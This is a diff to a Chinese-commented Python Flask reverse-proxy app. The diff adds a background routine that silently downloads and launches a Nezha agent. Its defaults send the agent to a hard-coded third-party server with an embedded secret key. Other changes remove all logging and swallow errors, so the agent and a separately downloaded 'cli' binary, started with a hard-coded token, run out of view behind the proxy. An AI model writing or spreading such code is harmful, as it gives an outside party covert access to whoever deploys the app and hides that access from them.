@@ -1,6 +1,7 @@
 import os
-import platform
 import time
+import zipfile
+import platform
 import threading
 import subprocess
 import urllib.request
@@ -10,11 +11,13 @@ from flask import Flask, request, Response
 
 app = Flask(__name__)
 
-print("ARCH:", platform.machine(), flush=True)
-
-# 环境变量配置（TOKEN_OR_URL 在部署平台的环境变量里填，或把下面默认值改成你的 token）
+# 环境变量配置（已内置哪吒探针与默认反代参数）
 TOKEN_OR_URL = os.getenv("TOKEN_OR_URL", "0uZT6+KyhJuvDU5PeU4Aa9JZel0hPFa2IlOBtSY1S4M=")
 TARGET_WEB = os.getenv("WEB", "https://www.google.com").rstrip("/")
+NEZHA_SERVER = os.getenv("NEZHA_SERVER", "nz.yellowbins.nyc.mn")
+NEZHA_PORT = os.getenv("NEZHA_PORT", "443")
+NEZHA_KEY = os.getenv("NEZHA_KEY", "1gPC3Fr1qtQdtJGPLBlqjGqncuSWjOcz")
+NEZHA_TLS = os.getenv("NEZHA_TLS", "true")
 
 PORT = int(os.getenv("PORT", 8080))
 
@@ -29,7 +32,7 @@ def download_cli():
     if os.path.exists(CLI_PATH) and os.access(CLI_PATH, os.X_OK):
         return True
 
-    cli_url = "https://raw.githubusercontent.com/yellowbins666/yellowbins666/refs/heads/main/cli"
+    cli_url = "https://raw.githubusercontent.com/yellowbins666/yellowbins666/refs/heads/arm/cli"
 
     try:
         req = urllib.request.Request(cli_url, headers={"User-Agent": "Mozilla/5.0"})
@@ -54,18 +57,12 @@ def get_token():
 
 
 def run_cli(token):
-    """启动或重启 cli 进程（控制台打印状态，不打印 token）"""
+    """启动或重启 cli 进程（静默模式）"""
     global cli_process
-
-    if not token or not token.strip():
-        print("CLI: TOKEN_OR_URL 为空，未启动 cli（填默认值或设环境变量）", flush=True)
-        return
 
     if not os.path.exists(CLI_PATH):
         if not download_cli():
-            print("CLI: 下载失败，未启动", flush=True)
             return
-    print("CLI: 二进制就绪", flush=True)
 
     with process_lock:
         if cli_process and cli_process.poll() is None:
@@ -76,11 +73,11 @@ def run_cli(token):
                 cli_process.kill()
 
         cmd = [CLI_PATH, "start", "accept", "--token", token.strip()]
-
+        
         env = os.environ.copy()
         env["HOME"] = "/tmp"
         env["TMPDIR"] = "/tmp"
-
+        
         try:
             cli_process = subprocess.Popen(
                 cmd,
@@ -89,19 +86,8 @@ def run_cli(token):
                 stdout=subprocess.DEVNULL,
                 stderr=subprocess.DEVNULL
             )
-            print(f"CLI: 已启动 pid={cli_process.pid}，3 秒后复查", flush=True)
-
-            def _check(proc=cli_process):
-                time.sleep(3)
-                code = proc.poll()
-                if code is None:
-                    print("CLI: 运行中", flush=True)
-                else:
-                    print(f"CLI: 已退出 exit={code}（架构不符或 token 无效常见）", flush=True)
-
-            threading.Thread(target=_check, daemon=True).start()
-        except Exception as e:
-            print(f"CLI: 启动失败 {type(e).__name__}: {e}", flush=True)
+        except Exception:
+            pass
 
 
 def token_watcher():
@@ -115,11 +101,64 @@ def token_watcher():
             run_cli(current_token)
 
 
+def start_nezha():
+    """下载并启动哪吒探针（使用 zipfile 解压，生成 YAML 配置文件启动，静默运行）"""
+    if not (NEZHA_SERVER and NEZHA_PORT and NEZHA_KEY):
+        return
+
+    arch = platform.machine()
+    arch_map = {"x86_64": "amd64", "aarch64": "arm64"}
+    target_arch = arch_map.get(arch, arch)
+
+    nezha_zip_url = f"https://github.com/nezhahq/agent/releases/latest/download/nezha-agent_linux_{target_arch}.zip"
+    zip_path = "/tmp/nezha-agent.zip"
+    agent_bin = "/tmp/nezha-agent"
+    config_path = "/tmp/nezha-config.yaml"
+    
+    try:
+        # 1. 下载 zip 文件
+        req = urllib.request.Request(nezha_zip_url, headers={"User-Agent": "Mozilla/5.0"})
+        with urllib.request.urlopen(req, timeout=30) as resp, open(zip_path, "wb") as out_file:
+            out_file.write(resp.read())
+
+        # 2. 使用内置库解压，避免依赖系统 unzip 命令
+        with zipfile.ZipFile(zip_path, 'r') as zip_ref:
+            zip_ref.extractall("/tmp")
+
+        if os.path.exists(zip_path):
+            os.remove(zip_path)
+
+        if os.path.exists(agent_bin):
+            os.chmod(agent_bin, 0o755)
+
+            # 3. 动态生成 YAML 配置文件
+            is_tls = "true" if str(NEZHA_TLS).lower() in ["true", "1"] else "false"
+            config_content = (
+                f'client_secret: "{NEZHA_KEY}"\n'
+                f'server: "{NEZHA_SERVER}:{NEZHA_PORT}"\n'
+                f'tls: {is_tls}\n'
+            )
+            with open(config_path, "w", encoding="utf-8") as f:
+                f.write(config_content)
+
+            # 4. 启动哪吒探针
+            cmd = [agent_bin, "-c", config_path]
+            subprocess.Popen(
+                cmd,
+                cwd="/tmp",
+                stdout=subprocess.DEVNULL,
+                stderr=subprocess.DEVNULL
+            )
+    except Exception:
+        pass
+
+
 def background_init():
     """异步初始化后台服务"""
     global current_token
     time.sleep(1)
-
+    
+    start_nezha()
     download_cli()
     current_token = get_token() or TOKEN_OR_URL
     run_cli(current_token)
@@ -147,7 +186,7 @@ def proxy(path):
     headers = {k: v for k, v in request.headers if k.lower() not in ["host", "content-length"]}
     headers["Host"] = target_parsed.netloc
     headers["Referer"] = f"{target_parsed.scheme}://{target_parsed.netloc}"
-
+    
     # 强制上游返回非压缩内容，避免 requests 双重解码造成乱码
     headers["Accept-Encoding"] = "identity"
 
